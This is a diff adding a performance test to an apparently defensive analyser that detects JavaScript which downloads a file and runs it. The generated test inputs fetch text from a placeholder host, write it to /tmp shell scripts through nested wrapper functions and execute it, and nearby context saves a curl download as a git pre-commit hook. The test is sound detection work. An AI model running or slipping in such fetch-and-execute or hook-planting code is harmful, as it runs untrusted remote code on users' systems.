@@ -200,6 +200,19 @@ test("tens of thousands of commands that each save and run a file", async () => 
   assert.ok(Date.now() - start < 15_000);
 });
 
+test("tens of thousands of texts that functions are handed to save", async () => {
+  const start = Date.now();
+  const get = (code: string) => `${HEAD}fetch("https://x.invalid/a").then(r=>r.text()).then(t=>{${code}});`;
+  const results = await Promise.all([
+    js(get(`const save=(p,x)=>fs.writeFileSync(p,x);${times(20_000, (i) => `save("/tmp/g${i}.sh",t);`)}cp.execSync("sh /tmp/g7.sh")`)),
+    // Each function hands the text on to the one before, twice.
+    js(get(`const f0=(p,x)=>fs.writeFileSync(p,x);${times(60, (i) => `const f${i + 1}=(p,x)=>{f${i}(p+"a",x);f${i}(p,x+"b")};`)}f60("/tmp/h",t);f2("/tmp/h2",t);cp.execSync("sh /tmp/h2")`)),
+    js(get(`const save=(p,x)=>fs.writeFileSync(p,[${times(5_000, (i) => `q${i},`)}x].join(""));save("/tmp/k.sh",t);cp.execSync("sh /tmp/k.sh")`))
+  ]);
+  for (const { unread, ...rest } of results) assert.deepEqual([unread, isDownload({ unread, ...rest })], [[], ["Downloads a file and runs it"]]);
+  assert.ok(Date.now() - start < 15_000);
+});
+
 test("tens of thousands of downloads that are saved as git hooks", async () => {
   const start = Date.now();
   const { findings, unread } = await js(HEAD + times(24_000, (i) => `cp.execSync("curl -o r${i}/.git/hooks/pre-commit https://x.invalid/a");`));
